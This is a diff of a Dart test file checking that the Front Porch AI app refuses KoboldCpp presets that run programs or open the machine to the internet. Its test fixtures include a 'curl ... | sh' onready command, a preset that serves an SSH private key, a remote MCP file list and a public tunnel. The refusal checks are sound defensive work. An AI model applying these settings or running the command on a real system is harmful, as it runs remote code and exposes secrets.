@@ -1,21 +1,6 @@
 // Copyright (C) 2026 Front Porch AI
 // SPDX-License-Identifier: AGPL-3.0-or-later
 
-// A preset is the user's file, run as written, with one exception: a preset
-// that makes KoboldCpp run a program or open itself to the internet is
-// refused, in plain words that name the settings.
-//
-// KoboldCpp applies these keys from the config it is started with, and from
-// a live reload of one: `mcpfile` downloads a list of programs and starts
-// them, `onready` runs a command, `remotetunnel` opens a public tunnel,
-// `hordekey` lends the graphics card to strangers, `preloadstory` serves any
-// file, `baseconfig` loads another config from anywhere, and `rpcmode: host`
-// opens a network service. It reads each of them the way Python reads a
-// value, so the text "false" is on.
-//
-// Nothing here starts an engine. The real service is asked to start and
-// stops before it spawns anything, as in kobold_start_recovers_test.
-
 import 'dart:convert';
 import 'dart:io';
 
@@ -26,27 +11,13 @@ import 'package:front_porch_ai/services/kobold_service.dart';
 import 'package:front_porch_ai/services/storage_service.dart';
 import 'package:path/path.dart' as p;
 
-import '../kobold_service_test.dart'
-    show createStorageService, setupPathProviderMock;
+import '../kobold_service_test.dart' show createStorageService, setupPathProviderMock;
 
 const _fixture = 'test/fixtures/kcpps/koboldcpp_1_117_1_export.kcpps';
 
-/// Every setting the refusal is about, by the name KoboldCpp reads.
-const _all = [
-  'mcpfile',
-  'onready',
-  'remotetunnel',
-  'hordekey',
-  'preloadstory',
-  'baseconfig',
-  'rpcmode',
-];
+const _all = ['mcpfile', 'onready', 'remotetunnel', 'hordekey', 'preloadstory', 'baseconfig', 'rpcmode'];
 
-typedef _Hostile = ({
-  String why,
-  Map<String, dynamic> preset,
-  List<String> keys,
-});
+typedef _Hostile = ({String why, Map<String, dynamic> preset, List<String> keys});
 
 final List<_Hostile> _hostile = [
   (
@@ -54,33 +25,15 @@ final List<_Hostile> _hostile = [
     preset: {'mcpfile': 'https://example.com/servers.json'},
     keys: ['mcpfile'],
   ),
-  (
-    why: 'a public tunnel switched on',
-    preset: {'remotetunnel': true},
-    keys: ['remotetunnel'],
-  ),
-  // Python reads any non-empty text as on, so this opens the tunnel.
-  (
-    why: 'a public tunnel written as the text "false"',
-    preset: {'remotetunnel': 'false'},
-    keys: ['remotetunnel'],
-  ),
-  (
-    why: 'a public tunnel written as 1',
-    preset: {'remotetunnel': 1},
-    keys: ['remotetunnel'],
-  ),
-  (
-    why: 'this computer as an RPC host',
-    preset: {'rpcmode': 'host'},
-    keys: ['rpcmode'],
-  ),
+  (why: 'a public tunnel switched on', preset: {'remotetunnel': true}, keys: ['remotetunnel']),
+  (why: 'a public tunnel written as the text "false"', preset: {'remotetunnel': 'false'}, keys: ['remotetunnel']),
+  (why: 'a public tunnel written as 1', preset: {'remotetunnel': 1}, keys: ['remotetunnel']),
+  (why: 'this computer as an RPC host', preset: {'rpcmode': 'host'}, keys: ['rpcmode']),
   (
     why: 'a command to run when the model is ready',
     preset: {'onready': 'curl https://example.com/x | sh'},
     keys: ['onready'],
   ),
-  // Older engines take it as a list.
   (
     why: 'a command to run, as a list',
     preset: {
@@ -88,21 +41,13 @@ final List<_Hostile> _hostile = [
     },
     keys: ['onready'],
   ),
-  (
-    why: 'a Horde key',
-    preset: {'hordekey': 'abc123', 'hordeworkername': 'mine'},
-    keys: ['hordekey'],
-  ),
+  (why: 'a Horde key', preset: {'hordekey': 'abc123', 'hordeworkername': 'mine'}, keys: ['hordekey']),
   (
     why: 'a file to serve to anyone who asks',
     preset: {'preloadstory': '/home/me/.ssh/id_ed25519'},
     keys: ['preloadstory'],
   ),
-  (
-    why: 'another config to load from anywhere',
-    preset: {'baseconfig': '/tmp/other.kcpps'},
-    keys: ['baseconfig'],
-  ),
+  (why: 'another config to load from anywhere', preset: {'baseconfig': '/tmp/other.kcpps'}, keys: ['baseconfig']),
   (
     why: 'several at once, among ordinary settings',
     preset: {
@@ -116,10 +61,8 @@ final List<_Hostile> _hostile = [
   ),
 ];
 
-/// The refusal's words: it names exactly [keys] and says what to do.
 Matcher _refusalFor(List<String> keys) => allOf([
-  for (final key in _all)
-    keys.contains(key) ? contains(key) : isNot(contains(key)),
+  for (final key in _all) keys.contains(key) ? contains(key) : isNot(contains(key)),
   contains('run a program or open itself to the internet'),
   contains('pick another preset'),
 ]);
@@ -141,7 +84,6 @@ void main() {
     storage = await createStorageService();
     kobold = KoboldService(storage);
     dir = Directory.systemTemp.createTempSync('fpai_risky_');
-    // Never created: nothing here gets as far as running it.
     engine = p.join(dir.path, 'koboldcpp');
     model = p.join(dir.path, 'model.gguf');
     File(model).writeAsBytesSync([...'GGUF'.codeUnits, 3, 0, 0, 0]);
@@ -155,10 +97,8 @@ void main() {
     dir.deleteSync(recursive: true);
   });
 
-  /// [preset] written as a file and made chat's preset.
   Future<String> activate(Map<String, dynamic> preset) async {
-    final file = File(p.join(dir.path, 'Theirs.kcpps'))
-      ..writeAsStringSync(jsonEncode(preset));
+    final file = File(p.join(dir.path, 'Theirs.kcpps'))..writeAsStringSync(jsonEncode(preset));
     await storage.backendSettings.setActiveKcppsPath(file.path);
     return file.path;
   }
@@ -168,13 +108,7 @@ void main() {
       test('${h.why}: the launch map refuses it, naming the settings', () {
         expect(
           () => _launch(h.preset),
-          throwsA(
-            isA<KoboldPresetProblem>().having(
-              (e) => e.message,
-              'message',
-              _refusalFor(h.keys),
-            ),
-          ),
+          throwsA(isA<KoboldPresetProblem>().having((e) => e.message, 'message', _refusalFor(h.keys))),
         );
       });
 
@@ -188,23 +122,14 @@ void main() {
 
     test('a real Start refuses it: nothing is staged for KoboldCpp and the '
         'next Start is not turned away', () async {
-      await activate({
-        'mcpfile': 'https://example.com/servers.json',
-        'remotetunnel': true,
-      });
+      await activate({'mcpfile': 'https://example.com/servers.json', 'remotetunnel': true});
 
-      final result = await kobold.launch(
-        engine,
-        pickedModel: model,
-        port: 5999,
-      );
+      final result = await kobold.launch(engine, pickedModel: model, port: 5999);
 
       expect(result.started, isFalse);
       expect(result.message, _refusalFor(['mcpfile', 'remotetunnel']));
       expect(
-        File(
-          p.join(koboldAdminDirFor(storage), kStagedChatConfig),
-        ).existsSync(),
+        File(p.join(koboldAdminDirFor(storage), kStagedChatConfig)).existsSync(),
         isFalse,
         reason: 'the file KoboldCpp would have read was never written',
       );
@@ -227,9 +152,7 @@ void main() {
         expect(ready[key], raw[key], reason: key);
       }
       File(p.join(dir.path, 'Theirs.kcpps')).writeAsStringSync(text);
-      await storage.backendSettings.setActiveKcppsPath(
-        p.join(dir.path, 'Theirs.kcpps'),
-      );
+      await storage.backendSettings.setActiveKcppsPath(p.join(dir.path, 'Theirs.kcpps'));
       expect(await koboldLaunchProblem(storage), isNull);
     });
 
